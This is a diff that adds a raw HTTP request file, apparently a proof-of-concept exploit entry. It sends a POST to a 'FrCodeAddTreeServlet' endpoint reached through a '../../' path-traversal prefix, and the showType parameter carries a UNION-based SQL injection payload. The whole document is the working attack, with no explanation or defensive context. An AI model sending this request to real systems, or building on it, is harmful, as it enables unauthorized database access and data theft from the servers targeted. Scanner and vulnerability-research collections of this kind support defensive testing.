@@ -1,0 +1,5 @@
+POST /templates/attestation/../../servlet/FrCodeAddTreeServlet HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+params=&issuperuser=&parentid=&privType=&manageprive=&action=&target=&showType=1'+UNION+ALL+SELECT+123,NULL,NULL,NULL,NULL,NULL--+
